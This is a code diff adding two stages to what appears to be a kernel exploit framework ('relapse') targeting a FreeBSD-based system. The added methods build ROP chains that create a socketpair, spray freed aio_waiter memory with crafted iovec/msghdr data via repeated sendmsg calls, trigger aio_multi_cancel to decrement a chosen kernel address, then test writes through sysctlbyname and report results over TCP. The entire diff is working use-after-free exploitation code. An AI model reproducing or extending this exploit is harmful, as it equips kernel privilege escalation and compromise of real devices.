@@ -526,6 +526,123 @@ class RelapseStageMixin:
         r.set(na_slot, r.addr(name_off))
         return r.build(auto_ending=False)
 
+    def stage_setup_spray_socket(self):
+        """Create a socketpair for the sendmsg UAF spray.
+        Returns 8B: [spray_fd0(4), spray_fd1(4)]."""
+        print(f'[relapse] Stage: setup_spray_socket')
+        r = self._new_rop()
+        self._diag_marker(r, b'S:SPRAYS')
+        S = self.SCRATCH
+        spray_pair = S + 0xB00
+        r.align()
+        r.pop_rdi(AF_UNIX); r.pop_rdx(0)
+        r.pop_rsi(SOCK_STREAM); r.pop_rcx(spray_pair)
+        r.call_lk('socketpair')
+        buf_slot = r.tcp_send(8)
+        r.set(buf_slot, spray_pair)
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+        return r.build(auto_ending=False)
+
+    def stage_cancel_spray_and_test(self, group_ids_data, cancel_index,
+                                    spray_fd, target_kaddr, mutex_kaddr,
+                                    name, num_reqs, test_value=0x41414141,
+                                    spray_count=0x100):
+        """Wobkot-style sendmsg spray + cancel + sysctl write test.
+
+        Before cancelling, sprays the freed aio_waiter memory with iovec
+        data containing the target address, so the cancel decrements it."""
+        print(f'[relapse] Stage: spray_cancel #{cancel_index} + write_test')
+        r = self._new_rop()
+        self._diag_marker(r, b'S:CANCEL')
+        S = self.SCRATCH
+        states_buf = S + 0xD00
+        out_buf = S + 0x1F00
+        lenp = S + 0x1F10
+        val_buf = S + 0x1F18
+
+        # Build iovec array and msghdr in scratch memory.
+        # iovec: { iov_base(8), iov_len(8) } = 16 bytes each
+        # waiter_size = num_reqs * 0x38, iov_count = align_up(waiter_size, 16) / 16
+        waiter_size = num_reqs * 0x38
+        iov_size = (waiter_size + 15) & ~15
+        iov_count = iov_size // 16
+        iov_buf = S + 0xE00
+        msghdr_buf = S + 0xD10
+
+        # Build iovec[0] = {target_kaddr, 0}, iovec[1] = {mutex_kaddr, 0}
+        # store writes 8 bytes at [RDI], so use 8-byte aligned offsets.
+        r.pop_rax(target_kaddr)
+        r.pop_rdi(iov_buf + 0x00); r.store()
+        r.pop_rax(0)
+        r.pop_rdi(iov_buf + 0x08); r.store()
+        r.pop_rax(mutex_kaddr)
+        r.pop_rdi(iov_buf + 0x10); r.store()
+        r.pop_rax(0)
+        r.pop_rdi(iov_buf + 0x18); r.store()
+
+        # Build msghdr (FreeBSD 64-bit):
+        #   +0x00: msg_name(8)=0  +0x08: msg_namelen(4)=0 +pad(4)
+        #   +0x10: msg_iov(8)     +0x18: msg_iovlen(4) +pad(4)
+        #   +0x20: msg_control(8) +0x28: msg_controllen(4) + msg_flags(4)
+        r.pop_rax(0)
+        r.pop_rdi(msghdr_buf + 0x00); r.store()
+        r.pop_rdi(msghdr_buf + 0x08); r.store()
+        r.pop_rax(iov_buf)
+        r.pop_rdi(msghdr_buf + 0x10); r.store()
+        r.pop_rax(iov_count)
+        r.pop_rdi(msghdr_buf + 0x18); r.store()
+        r.pop_rax(0)
+        r.pop_rdi(msghdr_buf + 0x20); r.store()
+        r.pop_rdi(msghdr_buf + 0x28); r.store()
+
+        # Spray: sendmsg(spray_fd, msghdr_buf, 0) × spray_count
+        SYS_SENDMSG = 0x1C
+        for _ in range(spray_count):
+            r.align()
+            r.pop_rax(SYS_SENDMSG)
+            r.set_args(spray_fd, msghdr_buf, 0)
+            r.qw(r._lk('clean_syscall'))
+
+        # Cancel one group
+        gid = struct.unpack_from('<I', group_ids_data, cancel_index * 4)[0]
+        r.align()
+        cancel_rdi = r.pos() + 8
+        r.pop_rdi(0)
+        r.pop_rdx(states_buf); r.pop_rsi(1)
+        r.call_lk('aio_multi_cancel')
+
+        # Sysctl read → write → read (same as stage_cancel_and_test)
+        r.pop_rax(4)
+        r.pop_rdi(lenp); r.store()
+        r.align()
+        na_slot = r.pos() + 8
+        r.pop_rdi(0); r.pop_rdx(lenp); r.pop_rsi(out_buf); r.pop_rcx(0)
+        r.call_lk('sysctlbyname')
+        r.pop_rax(test_value)
+        r.pop_rdi(val_buf); r.store()
+        r.align()
+        r.set_r8(4)
+        nw_slot = r.pos() + 8
+        r.pop_rdi(0); r.pop_rdx(0); r.pop_rsi(0); r.pop_rcx(val_buf)
+        r.call_lk('sysctlbyname')
+        r.pop_rax(4)
+        r.pop_rdi(lenp); r.store()
+        r.align()
+        nr_slot = r.pos() + 8
+        r.pop_rdi(0); r.pop_rdx(lenp); r.pop_rsi(out_buf + 4); r.pop_rcx(0)
+        r.call_lk('sysctlbyname')
+        r.pop_rdi(out_buf + 8); r.store()
+        buf_slot = r.tcp_send(12)
+        r.set(buf_slot, out_buf)
+        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE, conn_fd_loc=self.CONN_FD_LOC)
+        gid_off = r.place(struct.pack('<I', gid))
+        name_off = r.place(name.encode() + b'\x00')
+        r.set(cancel_rdi, r.addr(gid_off))
+        r.set(na_slot, r.addr(name_off))
+        r.set(nw_slot, r.addr(name_off))
+        r.set(nr_slot, r.addr(name_off))
+        return r.build(auto_ending=False)
+
     def stage_cancel_and_test(self, group_ids_data, cancel_index, name,
                               test_value=0x41414141):
         print(f'[relapse] Stage: cancel #{cancel_index} + write_test')
